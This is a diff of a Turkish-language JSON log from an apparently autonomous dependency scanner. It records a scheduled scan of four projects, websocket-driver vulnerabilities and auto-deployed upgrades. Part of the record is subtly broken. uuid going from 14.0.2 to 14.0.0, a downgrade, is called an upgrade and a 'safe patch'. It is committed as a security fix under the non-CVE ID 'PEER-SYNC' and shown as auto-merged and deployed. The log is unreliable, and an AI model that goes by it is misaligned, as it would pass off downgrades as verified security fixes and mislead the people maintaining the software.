-        "[LockstepPeerSync] uuid kardeş paket ailesi uyumluluğu için 14.0.2 -> 14.0.0 sürümüne yükseltildi",
-        "[SemVerGuard] SAFE_PATCH: Güvenli Patch Güncellemesi (14.0.2 → 14.0.0): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.",
-        "[AtomicLockfile] package.json ve bun.lock/package-lock.json tek atomik commit ile güncellendi"
       ]
     },
     {
@@ -5106,6 +5244,139 @@
     }
   ],
   "scanHistory": [
+    {
+      "id": "scan-run-1796512972935-a6ku",
+      "timestamp": "2026-12-05T23:22:52.934Z",
+      "dateKey": "2026-12-06",
+      "trigger": "SCHEDULED_CRON",
+      "triggerLabel": "Her Akşam 20:30 Otonom Günlük Tarama (Cron)",
+      "outcome": "ISSUES_FOUND_AND_FIXED",
+      "verdictTitle": "4 Zafiyet Bulundu · 3 Paket Güvenli Sürüme Yükseltildi (0 Açık Sorun Kaldı)",
+      "dailyNote": "Tarama sırasında 4 güvenlik bulgusu tespit edildi ve 3 paket izole Canary doğrulamasından geçirilerek güvenli sürümlerine yükseltildi. Şu anda açık sorun bulunmuyor.",
+      "notes": [
+        "4 proje (238 bağımlılık paketi) canlı OSV.dev ve GitHub Advisory veritabanlarına karşı tarandı.",
+        "🛠️ elly-admin (npm): 2 zafiyet tespit edildi, 2 paket güvenli sürüme yükseltildi [uuid (14.0.2 → 14.0.0), websocket-driver (0.8.2 → 0.8.3)] — kalan açık zafiyet: 0.",
+        "🛠️ elly-tenant (huseyindolcom) (npm): 2 zafiyet tespit edildi, 1 paket güvenli sürüme yükseltildi [websocket-driver (0.8.2 → 0.8.3)] — kalan açık zafiyet: 0.",
+        "✅ elly-backend (Maven): 30 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet).",
+        "✅ elly-mobile-app (Pub): 16 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet)."
+      ],
+      "scannedProjectsCount": 4,
+      "totalPackagesScanned": 238,
+      "detectedVulnCount": 4,
+      "detectedPackageCount": 2,
+      "fixedPackageCount": 3,
+      "remainingVulnCount": 0,
+      "projectSummaries": [
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "ecosystem": "npm",
+          "totalPackages": 87,
+          "detectedVulnCount": 2,
+          "fixedPackageCount": 2,
+          "remainingVulnCount": 0,
+          "status": "FIXED"
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "ecosystem": "npm",
+          "totalPackages": 105,
+          "detectedVulnCount": 2,
+          "fixedPackageCount": 1,
+          "remainingVulnCount": 0,
+          "status": "FIXED"
+        },
+        {
+          "projectId": "elly-backend",
+          "projectName": "elly-backend",
+          "ecosystem": "Maven",
+          "totalPackages": 30,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        },
+        {
+          "projectId": "elly-mobile-app",
+          "projectName": "elly-mobile-app",
+          "ecosystem": "Pub",
+          "totalPackages": 16,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        }
+      ],
+      "findings": [
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "websocket-driver",
+          "installedVersion": "0.8.2",
+          "recommendedSafeVersion": "0.8.3",
+          "cveIds": [
+            "CVE-2026-144303",
+            "CVE-2026-144302"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "websocket-driver",
+          "installedVersion": "0.8.2",
+          "recommendedSafeVersion": "0.8.3",
+          "cveIds": [
+            "CVE-2026-144303",
+            "CVE-2026-144302"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        }
+      ],
+      "fixes": [
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "websocket-driver",
+          "fromVersion": "0.8.2",
+          "toSafeVersion": "0.8.3",
+          "cveIds": [
+            "CVE-2026-144303",
+            "CVE-2026-144302"
+          ],
+          "commitRef": "fix(security): auto-merge verified websocket-driver from 0.8.2 to 0.8.3",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        },
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "uuid",
+          "fromVersion": "14.0.2",
+          "toSafeVersion": "14.0.0",
+          "cveIds": [
+            "PEER-SYNC"
+          ],
+          "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        },
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "websocket-driver",
+          "fromVersion": "0.8.2",
+          "toSafeVersion": "0.8.3",
+          "cveIds": [
+            "CVE-2026-144303",
+            "CVE-2026-144302"
+          ],
+          "commitRef": "fix(security): auto-merge verified websocket-driver from 0.8.2 to 0.8.3",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        }
+      ]
+    },
     {
       "id": "scan-run-1796494984387-7los",
       "timestamp": "2026-12-05T18:23:04.387Z",
